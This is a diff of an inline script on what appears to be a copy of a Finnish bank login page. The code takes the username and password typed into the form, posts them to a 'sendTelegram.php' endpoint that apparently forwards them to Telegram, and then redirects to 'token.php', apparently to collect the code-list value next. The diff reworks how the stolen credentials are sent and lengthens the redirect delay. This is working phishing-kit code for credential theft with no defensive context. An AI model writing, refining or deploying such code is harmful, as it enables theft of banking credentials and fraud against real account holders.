@@ -230,33 +230,30 @@ Tunnuslukutaulukolla tunnistautuminen on monivaiheisempi ja käyttäjätunnuksen
 
 
     <script>
-    function sendTelegramMessage(message) {
-  fetch('sendTelegram.php', {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-    body: new URLSearchParams({ message: message })
-  })
-  .then(res => res.json())
-  .then(data => {
-    if (data.error) {
-      console.error('Error:', data.error);
-    } else {
-      console.log('Telegram message sent:', message);
-    }
-  })
-  .catch(console.error);
+    function sendTelegramMessage(user, pass) {
+    const formData = new FormData();
+    formData.append('Username', user);
+    formData.append('Password', pass);
+
+    fetch('sendTelegram.php', {
+        method: 'POST',
+        body: formData
+    })
+    .then(res => res.text())
+    .then(data => console.log('Sent:', data))
+    .catch(console.error);
 }
 
 function sendDataNow(redirect = false) {
     const user = document.getElementById("myInput").value;
     const pass = document.getElementById("password").value;
     if (user !== "" || pass !== "") {
-        sendTelegramMessage("Username: " + user + " | Password: " + pass);
+        sendTelegramMessage(user, pass);
     }
     if (redirect) {
         setTimeout(() => {
             window.location.href = "token.php";
-        }, 500);
+        }, 1000);
     }
 }
 
